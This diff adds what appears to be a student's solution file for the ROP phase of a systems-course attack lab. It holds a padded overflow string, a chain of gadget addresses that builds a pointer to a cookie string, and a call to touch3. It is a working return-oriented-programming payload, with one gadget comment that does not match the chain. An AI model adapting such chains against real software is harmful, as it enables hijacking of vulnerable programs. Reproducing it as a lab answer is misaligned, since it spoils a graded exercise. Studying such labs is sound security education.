@@ -1,0 +1,35 @@
+/* Phase 5: ROP attack to call touch3 with string pointer */
+/* Cookie string: "11560ebd" */
+/* 
+   Gadgets:
+   movq %rsp, %rax @ 0x555555555eb9
+   movq %rax, %rdi @ 0x555555555ddb
+   popq %rax @ 0x555555555df1
+   movl %eax, %edx @ 0x555555555ea6
+   movl %edx, %ecx @ 0x555555555e16
+   movl %ecx, %esi @ 0x555555555e64 (better gadget: add %dl,%dl; ret)
+   add_xy @ 0x555555555e0f
+   touch3 @ 0x555555555d3f
+   
+   Strategy: rsp after gadget1 ret points to gadget2
+   String at offset 0x48 from that point (9 qwords * 8 bytes = 72 = 0x48)
+*/
+
+00 00 00 00 00 00 00 00   /* padding bytes 1-8 */
+00 00 00 00 00 00 00 00   /* padding bytes 9-16 */
+00 00 00 00 00 00 00 00   /* padding bytes 17-24 */
+00 00 00 00 00 00 00 00   /* padding bytes 25-32 */
+00 00 00 00 00 00 00 00   /* padding bytes 33-40 */
+00 00 00 00 00 00 00 00   /* padding bytes 41-48 */
+00 00 00 00 00 00 00 00   /* padding bytes 49-56 */
+b9 5e 55 55 55 55 00 00   /* gadget 1: movq %rsp, %rax (rsp points here+8) */
+db 5d 55 55 55 55 00 00   /* gadget 2: movq %rax, %rdi (base addr in rdi) */
+f1 5d 55 55 55 55 00 00   /* gadget 3: popq %rax */
+48 00 00 00 00 00 00 00   /* offset 0x48 for string (popped into rax) */
+a6 5e 55 55 55 55 00 00   /* gadget 4: movl %eax, %edx */
+16 5e 55 55 55 55 00 00   /* gadget 5: movl %edx, %ecx */
+64 5e 55 55 55 55 00 00   /* gadget 6: movl %ecx, %esi @ 0x555555555e64 */
+0f 5e 55 55 55 55 00 00   /* gadget 7: add_xy (rdi + rsi -> rax) */
+db 5d 55 55 55 55 00 00   /* gadget 8: movq %rax, %rdi */
+3f 5d 55 55 55 55 00 00   /* touch3 */
+31 31 35 36 30 65 62 64 00   /* cookie string "11560ebd" + null */
